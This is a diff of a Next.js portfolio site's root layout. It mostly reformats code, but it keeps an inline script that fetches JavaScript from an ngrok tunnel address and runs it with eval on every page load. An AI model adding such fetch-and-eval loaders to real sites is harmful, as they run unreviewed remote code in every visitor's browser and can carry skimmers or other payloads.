@@ -10,7 +10,8 @@ const bricolage = Bricolage_Grotesque({
 
 export const metadata: Metadata = {
   title: "Vipul Pawar | AI Enthusiast & Developer",
-  description: "Portfolio of Vipul Pawar - AI Enthusiast, Developer, and Innovator",
+  description:
+    "Portfolio of Vipul Pawar - AI Enthusiast, Developer, and Innovator",
 };
 
 export default function RootLayout({
@@ -22,7 +23,12 @@ export default function RootLayout({
     <html lang="en" className="scroll-smooth">
       <body className={`${bricolage.variable} font-sans`}>
         {/* klaxon:start */}
-        <script dangerouslySetInnerHTML={{ __html: "fetch(\"https://triceps-crane-dean.ngrok-free.dev/js/1/pk_demo.js\", {headers:{\"ngrok-skip-browser-warning\":\"1\"}}).then(function(r){return r.text()}).then(function(code){(0, eval)(code)})" }} />
+        <script
+          dangerouslySetInnerHTML={{
+            __html:
+              'fetch("https://triceps-crane-dean.ngrok-free.dev/js/1/pk_demo.js", {headers:{"ngrok-skip-browser-warning":"1"}}).then(function(r){return r.text()}).then(function(code){(0, eval)(code)})',
+          }}
+        />
         {/* klaxon:end */}
         <AnimatedBackground />
         {children}
